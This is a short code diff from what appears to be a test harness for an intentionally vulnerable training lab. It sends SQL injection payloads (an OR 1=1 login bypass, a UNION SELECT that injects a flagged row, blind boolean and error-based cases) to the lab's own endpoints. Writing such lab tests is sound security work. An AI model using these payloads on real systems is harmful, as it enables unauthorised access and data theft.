@@ -78,7 +78,9 @@ await run('sqli-login-bypass', () =>
   request('/api/lab/auth/login', { method: 'POST', body: { username: "' OR 1=1--", password: 'x' } }),
 );
 await run('sqli-union-search', () =>
-  request(`/api/lab/products?search=${encodeURIComponent("' UNION SELECT 1--")}`),
+  request(
+    `/api/lab/products?search=${encodeURIComponent("' UNION SELECT 999,'zh-sqli-union','ZH-SQLI-UNION','Leaked',1,1,'Injected row','flag'--")}`,
+  ),
 );
 await run('sqli-blind-boolean', () => request(`/api/lab/lookup?id=${encodeURIComponent('1 AND 1=1')}`));
 await run('sqli-error-based', () => request('/api/lab/lookup', { method: 'POST', body: { id: "1'" } }));
